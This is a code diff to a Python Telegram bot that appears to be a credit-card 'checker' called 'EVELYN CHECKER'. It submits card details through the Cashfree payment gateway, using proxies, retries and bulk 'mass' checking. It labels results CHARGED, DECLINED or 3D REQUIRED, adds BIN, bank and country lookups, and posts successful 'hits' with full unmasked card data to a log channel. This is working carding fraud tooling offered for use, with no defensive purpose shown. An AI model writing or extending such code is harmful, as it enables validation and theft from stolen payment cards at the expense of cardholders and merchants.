@@ -25,6 +25,7 @@ BOT_USERNAME = os.getenv("BOT_USERNAME", "")   # set via @BotFather
 # ==================== STATE ====================
 AUTHORIZED_USERS: Set[int] = {OWNER_ID}
 ACTIVE_KEYS: Dict[str, Optional[int]] = {}   # key -> user_id (None = unused)
+user_proxies: Dict[int, Optional[str]] = {}
 
 # ==================== HELPERS ====================
 
@@ -59,22 +60,57 @@ def parse_cards(text: str):
     return results
 
 
-def format_result(card_raw: str, result: Dict) -> str:
+def format_result(card_raw: str, result: Dict, card_bin: Optional[Dict] = None) -> str:
     msg = result.get("response", {}).get("message", {})
+    status = result.get("status", "UNKNOWN")
+    txn_status = msg.get("txnStatus", "N/A")
+    txn_message = msg.get("message", "N/A")
+    amount = msg.get("txnAmount", "N/A")
+
+    # Determine emoji label based on status
+    if txn_status == "SUCCESS":
+        verdict = "CHARGED"
+    elif txn_status == "FAILED":
+        verdict = "DECLINED"
+    elif txn_status == "AUTHENTICATION_REQUIRED":
+        verdict = "3D REQUIRED"
+    elif txn_status == "NO_RESULT":
+        verdict = "NO RESULT"
+    elif txn_status == "ERROR":
+        verdict = "ERROR"
+    else:
+        verdict = status
+
     digits = card_raw.replace("|", "").replace(" ", "")
     masked = digits[:6] + "*" * max(0, len(digits) - 10) + digits[-4:]
-    proxy = ""
-    parts = card_raw.split()
-    if len(parts) == 5:
-        proxy = f"\nProxy: `{parts[4]}`"
+
+    # BIN info
+    bin_info = "N/A"
+    bank = "N/A"
+    country = "N/A"
+    if card_bin:
+        scheme = card_bin.get("scheme", "N/A")
+        card_type = card_bin.get("type", "N/A")
+        bin_info = f"{scheme.upper()} - {card_type.upper()}"
+        bank = card_bin.get("bankName", "N/A")
+        country = card_bin.get("countryCode", "N/A")
+
     return (
-        f"💳 `{masked}`{proxy}\n"
-        f"Status: `{result.get('status', 'N/A')}`\n"
-        f"Txn: `{msg.get('txnStatus', 'N/A')}` — {msg.get('message', 'N/A')}\n"
+        f"⚡️ 𝐄𝐕𝐄𝐋𝐘𝐍 𝐂𝐇𝐄𝐂𝐊𝐄𝐑 ⚡️\n\n"
+        f"💎 {verdict} 💎\n\n"
+        f"💳 CC : {card_raw}\n"
+        f"🛒 Gateway : Cashfree\n"
+        f"📝 Response: {txn_status} — {txn_message}\n"
+        f"💵 Price   : ${amount}\n\n"
+        f"💳 BIN Info: {bin_info}\n"
+        f"🌐 Bank: {bank}\n"
+        f"🌐 Country: {country}\n\n"
+        f"━━━━━━━━━━━━━━━━━━━\n"
+        f"📬 Made by 𝒟𝒂𝒓𝒌 (https://t.me/sceloi)"
     )
 
 
-def run_flow(link: str, card: Card, amount: str, proxy: Optional[str] = None) -> Dict:
+def run_flow(link: str, card: Card, amount: str, proxy: Optional[str] = None) -> Tuple[Dict, Optional[Dict]]:
     old_stdout = sys.stdout
     sys.stdout = io.StringIO()
     try:
@@ -84,7 +120,8 @@ def run_flow(link: str, card: Card, amount: str, proxy: Optional[str] = None) ->
         result = flow.run()
     finally:
         sys.stdout = old_stdout
-    return result
+    card_bin = flow.card_bin if hasattr(flow, 'card_bin') else {}
+    return result, card_bin
 
 
 def is_terminal_result(result: Dict) -> bool:
@@ -96,11 +133,12 @@ def is_terminal_result(result: Dict) -> bool:
 
 
 async def run_with_retries(link: str, card: Card, amount: str,
-                           proxy: Optional[str] = None) -> Dict:
+                           proxy: Optional[str] = None) -> Tuple[Dict, Optional[Dict]]:
     last_result = None
+    last_card_bin = None
     for attempt in range(MAX_RETRIES + 1):
         try:
-            result = run_flow(link, card, amount, proxy)
+            result, card_bin = run_flow(link, card, amount, proxy)
         except Exception as exc:
             logger.exception("Flow error on attempt %d", attempt + 1)
             if attempt < MAX_RETRIES:
@@ -108,22 +146,23 @@ async def run_with_retries(link: str, card: Card, amount: str,
                 continue
             return {"status": "ERROR", "response": {
                 "message": {"txnStatus": "ERROR", "message": str(exc)}
-            }}
+            }}, None
 
         last_result = result
+        last_card_bin = card_bin
         if is_terminal_result(result):
-            return result
+            return result, card_bin
 
         txn_status = result.get("response", {}).get("message", {}).get("txnStatus", "")
         if txn_status == "AUTHENTICATION_REQUIRED":
-            return result
+            return result, card_bin
 
         if attempt < MAX_RETRIES:
             time.sleep(RETRY_DELAY)
 
     return last_result or {"status": "NO_RESULT", "response": {
         "message": {"txnStatus": "NO_RESULT", "message": "No terminal result after retries"}
-    }}
+    }}, last_card_bin
 
 
 def user_identity(update: Update) -> str:
@@ -135,7 +174,8 @@ def user_identity(update: Update) -> str:
 
 
 async def send_hit_log(context: ContextTypes.DEFAULT_TYPE, card_raw: str,
-                       result: Dict, user_id: int, user_name: str):
+                       result: Dict, user_id: int, user_name: str,
+                       card_bin: Optional[Dict] = None):
     if not LOG_CHANNEL:
         return
     msg = result.get("response", {}).get("message", {})
@@ -146,16 +186,29 @@ async def send_hit_log(context: ContextTypes.DEFAULT_TYPE, card_raw: str,
     txn_amount = msg.get("txnAmount", "N/A")
     txn_id = msg.get("transactionId", "N/A")
 
+    bin_info = "N/A"
+    bank = "N/A"
+    country = "N/A"
+    if card_bin:
+        scheme = card_bin.get("scheme", "N/A")
+        card_type = card_bin.get("type", "N/A")
+        bin_info = f"{scheme.upper()} - {card_type.upper()}"
+        bank = card_bin.get("bankName", "N/A")
+        country = card_bin.get("countryCode", "N/A")
+
     text = (
-        f"⚡ HIT → CHARGED\n"
-        f"🌐 Auto Cashfree ₹1\n"
-        f"🔗 𝑵 𝑰 𝑪 𝑲 (https://t.me/{BOT_USERNAME or 'Ccrio'})\n\n"
-        f"Card: `{masked}`\n"
-        f"Status: `{txn_status}`\n"
-        f"Amount: `{txn_amount}`\n"
-        f"Txn ID: `{txn_id}`\n"
-        f"User: {user_name} (`{user_id}`)\n"
-        f"Bot: @{BOT_USERNAME or 'Ccrio'}"
+        f"⚡️ 𝐄𝐕𝐄𝐋𝐘𝐍 𝐂𝐇𝐄𝐂𝐊𝐄𝐑 ⚡️\n\n"
+        f"💎 CHARGED 💎\n\n"
+        f"💳 CC : {card_raw}\n"
+        f"🛒 Gateway : Cashfree\n"
+        f"📝 Response: {txn_status} — {txn_message}\n"
+        f"💵 Price   : ${txn_amount}\n\n"
+        f"💳 BIN Info: {bin_info}\n"
+        f"🌐 Bank: {bank}\n"
+        f"🌐 Country: {country}\n\n"
+        f"━━━━━━━━━━━━━━━━━━━\n"
+        f"📬 User: {user_name} (`{user_id}`)\n"
+        f"🤖 Bot: @{BOT_USERNAME or 'Ccrio'}"
     )
     try:
         await context.bot.send_message(chat_id=LOG_CHANNEL, text=text, parse_mode="Markdown")
@@ -212,13 +265,13 @@ async def charge(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
     await update.message.reply_text("🔄 Checking card, please wait...")
 
-    result = await run_with_retries(link, card, amount, proxy)
-    await update.message.reply_text(format_result(args[0], result), parse_mode="Markdown")
+    result, card_bin = await run_with_retries(link, card, amount, proxy)
+    await update.message.reply_text(format_result(args[0], result, card_bin), parse_mode="Markdown")
 
     # Log hits to channel
     txn_status = result.get("response", {}).get("message", {}).get("txnStatus", "")
     if txn_status in ("SUCCESS", "FAILED", "CANCELLED", "USER_DROPPED"):
-        await send_hit_log(context, args[0], result, uid, user_identity(update))
+        await send_hit_log(context, args[0], result, uid, user_identity(update), card_bin)
 
 
 async def setproxy(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -352,8 +405,8 @@ async def mass(update: Update, context: ContextTypes.DEFAULT_TYPE):
         )
 
         try:
-            result = await run_with_retries(DEFAULT_LINK, card, DEFAULT_AMOUNT, effective_proxy)
-            results_text.append(format_result(raw, result))
+            result, card_bin = await run_with_retries(DEFAULT_LINK, card, DEFAULT_AMOUNT, effective_proxy)
+            results_text.append(format_result(raw, result, card_bin))
 
             status = result.get("status", "UNKNOWN")
             txn_status = result.get("response", {}).get("message", {}).get("txnStatus", "")
@@ -362,7 +415,7 @@ async def mass(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 auth_required += 1
             elif is_terminal_result(result):
                 done += 1
-                await send_hit_log(context, raw, result, uid, user_identity(update))
+                await send_hit_log(context, raw, result, uid, user_identity(update), card_bin)
             else:
                 failed += 1
         except Exception as exc:
